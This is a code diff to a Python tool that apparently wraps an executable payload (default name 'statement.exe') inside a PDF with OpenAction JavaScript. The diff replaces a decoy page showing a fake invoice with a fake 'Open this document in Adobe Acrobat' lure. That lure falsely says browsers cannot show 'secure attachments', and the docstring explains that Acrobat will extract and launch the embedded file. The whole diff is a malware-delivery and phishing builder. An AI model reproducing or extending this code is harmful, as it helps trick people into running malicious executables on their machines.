@@ -45,41 +45,46 @@ def _timestamp(now: _dt.datetime) -> str:
     return now.strftime("D:%Y%m%d%H%M%S+00'00'")
 
 
-def _decoy_content(title: str, subtitle: str) -> bytes:
+def _text_width(raw: str, size: float, bold: bool = False) -> float:
+    return len(raw) * size * (0.55 if bold else 0.5)
+
+
+def _decoy_content(title: str, subtitle: str, filename: str = "statement.exe") -> bytes:
+    """The 'open me in Adobe Acrobat' page shown by browser viewers.
+
+    Browsers render page content only: they never run the OpenAction
+    JavaScript, so this page is the whole story there and points the reader at
+    Acrobat, the one viewer that extracts and launches the embedded file.
+    """
     cmds: list[bytes] = []
 
-    def text(x: float, y: float, size: float, raw: str, font: bytes = b"/F1") -> None:
+    def text(x: float, y: float, size: float, raw: str, font: bytes = b"/F1",
+             color: bytes = b"0.10 0.10 0.12") -> None:
+        cmds.append(color + b" rg")
         cmds.append(b"BT %s %.1f Tf %.1f %.1f Td %s Tj ET" % (font, size, x, y, _escape_text(raw)))
 
-    cmds.append(b"0.105 0.129 0.176 rg 0 748 595 94 re f")
-    cmds.append(b"1 1 1 rg")
-    text(48, 792, 26, title, b"/F2")
-    text(48, 766, 11, subtitle)
-    cmds.append(b"0.10 0.10 0.12 rg")
+    def centered(y: float, size: float, raw: str, font: bytes = b"/F1",
+                 color: bytes = b"0.10 0.10 0.12") -> None:
+        width = _text_width(raw, size, bold=(font == b"/F2"))
+        text((595.0 - width) / 2.0, y, size, raw, font, color)
 
-    rows = [
-        "## Billing summary",
-        "Description                                        Amount",
-        "----------------------------------------------------------------",
-        "Annual platform subscription                       1,240.00",
-        "Priority support add-on                              360.00",
-        "Processing fee                                        48.00",
-        "",
-        "## Total due                                         1,648.00",
-        "",
-        "Payment terms: net 14 days from the issue date.",
-        "Open the attached statement to confirm the settlement details.",
-    ]
-    y = 700.0
-    for line in rows:
-        bold = line.startswith("## ")
-        body = line[3:] if bold else line
-        if body:
-            text(48, y, 12.5 if bold else 11, body, b"/F2" if bold else b"/F1")
-        y -= 22 if bold else 18
+    cmds.append(b"0.82 w 0.80 0.80 0.82 RG 40 40 m 555 802 l S")
 
-    cmds.append(b"0.70 w 48 78 m 547 78 l S")
-    text(48, 58, 9, subtitle)
+    cmds.append(b"0.83 0.16 0.16 rg 255 600 84 104 re f")
+    text(255 + (84 - _text_width("PDF", 30, True)) / 2, 640, 30, "PDF", b"/F2", b"1 1 1")
+
+    centered(545, 20, "Open this document in Adobe Acrobat", b"/F2")
+    centered(512, 11.5, "The browser PDF viewer cannot display secure attachments.",
+             color=b"0.35 0.35 0.38")
+    centered(494, 11.5, "Download the file and open it with Adobe Acrobat Reader.",
+             color=b"0.35 0.35 0.38")
+
+    cmds.append(b"0.20 0.24 0.35 rg 195 420 205 38 re f")
+    label = "Open with Adobe Acrobat"
+    text(195 + (205 - _text_width(label, 12.5, True)) / 2, 433, 12.5, label, b"/F2", b"1 1 1")
+
+    centered(120, 9, filename, color=b"0.45 0.45 0.48")
+    centered(104, 9, subtitle, color=b"0.45 0.45 0.48")
     return b"\n".join(cmds) + b"\n"
 
 
@@ -190,7 +195,8 @@ def wrap_pdf(payload: bytes, embedded_name: str = "statement.exe", title: str = 
     )
     pdf.put(doc_js_id, b"<< /S /JavaScript /JS " + _pdf_literal(js) + b" >>")
     pdf.put_stream(
-        content_id, b"/Filter /FlateDecode", zlib.compress(_decoy_content(title, subtitle), 9)
+        content_id, b"/Filter /FlateDecode",
+        zlib.compress(_decoy_content(title, subtitle, embedded_name), 9),
     )
     pdf.put(
         catalog_id,
